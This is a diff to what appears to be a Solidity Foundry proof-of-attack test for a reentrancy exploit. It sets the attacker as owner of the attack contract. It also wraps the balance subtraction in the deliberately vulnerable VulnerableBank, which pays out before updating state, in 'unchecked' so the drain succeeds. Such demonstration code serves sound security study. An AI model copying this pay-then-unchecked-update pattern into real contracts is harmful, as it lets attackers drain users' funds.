@@ -108,7 +108,8 @@ contract OptimizedReentrancyPoA is Test {
         // 为目标合约注入资金
         vm.deal(address(target), 10 ether);
         
-        // 部署攻击合约
+        // 部署攻击合约（所有权归攻击者）
+        vm.prank(ATTACKER_ADDR);
         attacker = new OptimizedReentrancyAttacker(address(target));
         console.log("Attacker deployed:", address(attacker));
         
@@ -208,7 +209,9 @@ contract VulnerableBank {
         (bool success, ) = msg.sender.call{value: amount}("");
         require(success, "Transfer failed");
         
-        balances[msg.sender] -= amount;
+        unchecked {
+            balances[msg.sender] -= amount;
+        }
     }
     
     function getBalance(address user) external view returns (uint256) {
